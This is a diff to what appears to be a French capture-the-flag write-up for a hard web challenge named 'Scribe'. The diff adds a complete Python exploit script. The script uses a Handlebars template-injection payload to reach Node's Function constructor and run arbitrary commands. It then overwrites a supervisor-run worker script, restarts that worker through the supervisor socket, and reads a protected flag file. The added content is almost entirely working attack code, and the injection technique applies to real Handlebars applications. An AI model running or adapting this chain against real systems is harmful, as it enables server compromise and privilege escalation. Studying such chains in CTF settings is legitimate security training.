@@ -147,17 +147,99 @@ python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 
 {% raw %}
 ```python
-# extrait : la primitive RCE Handlebars (payload push/pop/apply)
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Scribe" (Hack The Holiday's 2026, HARD, 450 pts)
+-------------------------------------------------------------------------
+Chaine : SSTI Handlebars (preview d'article) -> RCE dans le process Node
+         -> elevation de privilege (scribe -> deploy) via publisher.sh
+         -> lecture de /flag.txt (0600 deploy).
+
+Usage : python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
+"""
+import sys, json, base64, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost:3000"
+S = requests.Session()
+
+def preview(body):
+    """Rend un template d'article cote serveur et renvoie le HTML produit."""
+    r = S.post(BASE + "/preview",
+               headers={"Content-Type": "application/json"},
+               data=json.dumps({"id": "a1", "body": body}), timeout=30)
+    # on nettoie le HTML pour ne garder que le texte rendu
+    t = r.text
+    for a, b in [("&#x3D;", "="), ("&gt;", ">"), ("&lt;", "<"), ("&amp;", "&"),
+                 ("&#39;", "'"), ("&quot;", '"'), ("&#x27;", "'")]:
+        t = t.replace(a, b)
+    import re
+    t = re.sub(r"<[^>]+>", "", t)
+    return t.strip()
+
+# --- Primitive RCE : paye Handlebars qui atteint le constructeur Function ---
+# L'astuce "split/apply" evite que Handlebars n'ajoute son objet 'options'
+# comme argument du constructeur Function (ce qui casserait le corps).
 def rce_js(js_code):
     code = "return eval(process.mainModule.require('buffer')" \
-           ".Buffer.from('"+base64.b64encode(js_code.encode()).decode()+"','base64').toString());"
+           ".Buffer.from('" + base64.b64encode(js_code.encode()).decode() + "','base64').toString());"
     code = code.replace("\\", "\\\\").replace('"', '\\"')
-    return preview(
-      '{{#with "s" as |string|}}{{#with "e"}}{{#with split as |conslist|}}'
-      '{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{this.pop}}'
-      '{{#with string.split as |codelist|}}{{this.pop}}{{this.push "'+code+'"}}{{this.pop}}'
-      '{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}'
-      '{{/with}}{{/with}}{{/with}}{{/with}}')
+    payload = (
+        '{{#with "s" as |string|}}{{#with "e"}}'
+        '{{#with split as |conslist|}}'
+        '{{this.pop}}{{this.push (lookup string.sub "constructor")}}{{this.pop}}'
+        '{{#with string.split as |codelist|}}'
+        '{{this.pop}}{{this.push "' + code + '"}}{{this.pop}}'
+        '{{#each conslist}}{{#with (string.sub.apply 0 codelist)}}{{this}}{{/with}}{{/each}}'
+        '{{/with}}{{/with}}{{/with}}{{/with}}'
+    )
+    return preview(payload)
+
+def rce_cmd(cmd):
+    js = ("try{return process.mainModule.require('child_process')"
+          ".execSync(" + json.dumps(cmd) + ",{stdio:['pipe','pipe','pipe']}).toString();}"
+          "catch(e){return 'ERR:'+e.message;}")
+    return rce_js(js)
+
+def main():
+    # 1) Fingerprint : {{7*7}} declenche une "Parse error" typique de Handlebars
+    print("[*] Fingerprint :", preview("X{{7*7}}X")[:80])
+
+    # 2) Preuve RCE
+    print("[*] id  :", rce_cmd("id").strip())
+    print("[*] flag perms :", rce_cmd("ls -l /flag.txt").strip())
+
+    # 3) Elevation : reecrire le worker 'publisher' (ecrivable, tourne en deploy)
+    sh = ("#!/bin/sh\n"
+          "cp /flag.txt /tmp/scribeflag.txt 2>/dev/null\n"
+          "chmod 644 /tmp/scribeflag.txt 2>/dev/null\n"
+          "while true; do sleep 20; done\n")
+    writer = ("var fs=process.mainModule.require('fs');"
+              "fs.writeFileSync('/opt/scribe/publisher.sh'," + json.dumps(sh) + ");"
+              "return 'written';")
+    print("[*] publisher.sh :", rce_js(writer))
+
+    # 4) Redemarrer 'publisher' via la socket supervisor (accessible groupe scribe)
+    restart = r"""var http=process.mainModule.require('http');
+function rpc(m){return new Promise(function(res){
+ var xml='<?xml version="1.0"?><methodCall><methodName>'+m+
+   '</methodName><params><param><value><string>publisher</string></value></param></params></methodCall>';
+ var req=http.request({socketPath:'/var/run/supervisor.sock',path:'/RPC2',method:'POST',
+   headers:{'Content-Type':'text/xml','Content-Length':Buffer.byteLength(xml)}},
+   function(r){var b='';r.on('data',d=>b+=d);r.on('end',()=>res(b));});
+ req.on('error',e=>res('ERR'+e.message));req.write(xml);req.end();});}
+(async()=>{await rpc('supervisor.stopProcess');await new Promise(r=>setTimeout(r,500));
+ await rpc('supervisor.startProcess');})();return 'restarted';"""
+    print("[*] restart :", rce_js(restart))
+
+    # 5) Le flag a ete copie en 0644 par le process deploy -> on le lit
+    import time; time.sleep(2)
+    print("[*] pubid :", rce_cmd("cat /tmp/pubid.txt 2>/dev/null").strip())
+    flag = rce_cmd("cat /tmp/scribeflag.txt").strip()
+    print("\n[+] FLAG :", flag)
+
+if __name__ == "__main__":
+    main()
 ```
 {% endraw %}
 
